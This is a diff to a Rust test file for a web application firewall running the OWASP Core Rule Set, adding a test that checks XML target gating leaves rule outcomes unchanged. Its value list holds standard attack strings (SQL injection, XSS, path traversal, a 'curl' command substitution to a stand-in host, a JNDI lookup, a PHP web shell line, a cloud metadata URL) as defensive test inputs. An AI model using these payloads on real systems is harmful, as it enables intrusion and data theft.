@@ -1089,7 +1089,7 @@ fn stock_crs_blocks_attacks_and_passes_ordinary_traffic() {
 ///
 /// The corpus above runs at one level and the test before this one at the
 /// default. Level 3 is the one where the gates directly before a rule file's
-/// end marker fire (see `tests/skip_after_adjacent_marker.rs`), which used to
+/// end marker fire (see `tests/it/skip_after_adjacent_marker.rs`), which used to
 /// end the phase before the blocking evaluation.
 #[test]
 fn stock_crs_blocks_an_attack_at_every_paranoia_level() {
@@ -1137,6 +1137,112 @@ type CorpusSite = (
 
 /// What a stage runs as: a host, its preset, and which rule ids to compare.
 type AsSite<'a> = (&'a str, Option<u16>, &'a dyn Fn(&str) -> bool);
+
+/// The same over XML bodies: `XML:/*` and `XML://@*` are passed over by
+/// what every value of the flattened body holds together.
+#[test]
+fn passing_over_xml_targets_changes_no_outcome() {
+    let Some(dir) = crs_dir() else { return };
+    let m = load(&dir, FTW_SETUP);
+    const VALUES: &[&str] = &[
+        "1' UNION SELECT password FROM users--",
+        "' OR '1'='1",
+        "<script>alert(1)</script>",
+        "onerror=alert(document.cookie)",
+        "../../../../etc/passwd",
+        "; cat /etc/passwd",
+        "$(curl http://x.test/a)",
+        "${jndi:ldap://x.test/a}",
+        "<?php system($_GET['c']); ?>",
+        "http://169.254.169.254/latest/meta-data/",
+        "php://filter/convert.base64-encode/resource=x",
+        "1 AND sleep(10)",
+        "eval(base64_decode('x'))",
+        "{{7*7}}",
+        "ACME Ltd",
+        "fresh & ready",
+        "42",
+        "",
+        "  ",
+        "héllo wörld",
+        "a.b-c_d:e",
+        "select a plan",
+        "O'Brien",
+        "%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    ];
+    let mut seed = 0x5eed_u64;
+    let mut next = |n: usize| {
+        seed ^= seed << 13;
+        seed ^= seed >> 7;
+        seed ^= seed << 17;
+        (seed % n as u64) as usize
+    };
+    let escape = |v: &str| {
+        v.replace('&', "&amp;")
+            .replace('<', "&lt;")
+            .replace('"', "&quot;")
+    };
+    let (mut differences, mut over_xml) = (Vec::new(), 0u32);
+    for i in 0..2_000 {
+        let mut body = String::from("<?xml version=\"1.0\"?><order id=\"7\">");
+        for _ in 0..1 + next(6) {
+            let value = VALUES[if next(4) == 0 {
+                next(VALUES.len())
+            } else {
+                14 + next(VALUES.len() - 14)
+            }];
+            match next(5) {
+                0 => body += &format!("<item><name>{}</name></item>", escape(value)),
+                1 => body += &format!("<item ref=\"{}\"/>", escape(value)),
+                2 => {
+                    let cut = value.len() / 2;
+                    let cut = (cut..=value.len()).find(|&c| value.is_char_boundary(c));
+                    let (a, b) = value.split_at(cut.unwrap_or(0));
+                    body += &format!("<q>{}<b>{}</b></q>", escape(a), escape(b));
+                }
+                3 => body += &format!("<note><![CDATA[{value}]]></note>"),
+                _ => body += &format!("<n a=\"x\">{}</n>", escape(value)),
+            }
+        }
+        body += "</order>";
+        let ct = ["application/xml", "text/xml", "application/soap+xml"][next(3)];
+        let input = Input {
+            method: Some("POST".into()),
+            uri: Some("/orders".into()),
+            headers: [
+                ("Host", "example.com"),
+                ("User-Agent", "test"),
+                ("Content-Type", ct),
+            ]
+            .into_iter()
+            .map(|(k, v)| (k.into(), wafi_common::json::Value::String(v.into())))
+            .collect(),
+            data: Some(wafi_common::json::Value::String(body.clone())),
+            ..Input::default()
+        };
+        wafi_modsec::engine::set_target_gates(true);
+        let _ = run_stage_as(&m, &input, None);
+        let (a, a_trace) = run_stage_as(&m, &input, None);
+        wafi_modsec::engine::set_target_gates(false);
+        let (b, b_trace) = run_stage_as(&m, &input, None);
+        wafi_modsec::engine::set_target_gates(true);
+        over_xml += u32::from(a_trace.contains("XML:"));
+        if a.ids != b.ids || a.log != b.log || a_trace != b_trace {
+            differences.push(format!(
+                "#{i} {body}:\n  gated {:?}\n{a_trace}  ungated {:?}\n{b_trace}",
+                a.ids, b.ids
+            ));
+        }
+    }
+    eprintln!("XML gated against ungated: {over_xml} of 2000 matched on XML values");
+    assert!(over_xml > 500, "{over_xml}");
+    assert!(
+        differences.is_empty(),
+        "{} differences, the first:\n{}",
+        differences.len(),
+        differences[0]
+    );
+}
 
 /// Rules and targets passed over before their values are visited
 /// (`plan::Gate`: the presence and widths of the request's collections,
